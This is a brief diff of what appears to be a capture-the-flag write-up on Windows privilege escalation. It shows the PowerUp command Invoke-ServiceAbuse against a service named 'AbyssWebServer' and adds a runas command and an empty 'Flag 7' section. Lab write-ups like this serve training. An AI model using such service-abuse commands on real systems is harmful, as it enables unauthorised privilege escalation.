@@ -50,3 +50,15 @@ Invoke-AllChecks
 ```powershell
 Invoke-ServiceAbuse -Name 'AbyssWebServer'
 ```
+
+```powershell
+runas /user:john cmd.exe 
+```
+
+---
+
+### Flag 7
+
+```
+
+```
